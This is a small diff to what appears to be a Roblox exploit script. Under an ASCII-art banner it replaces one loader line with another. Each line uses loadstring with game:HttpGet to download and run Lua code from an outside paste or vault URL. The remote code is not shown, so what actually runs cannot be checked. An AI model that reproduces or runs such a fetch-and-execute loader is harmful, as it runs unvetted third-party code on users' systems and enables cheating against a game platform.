@@ -332,4 +332,5 @@ _MM_   YM._MM__MM_    `YMMM9'Yb.      _MM_    _MM_  YMMM9MM_MYMMMM9
 
 
 
-loadstring(game:HttpGet("https://vault.pandauth.com/vss/08837219e45411a3"))()
+
+loadstring(game:HttpGet("https://pastefy.app/NN4J4TBF/raw"))()
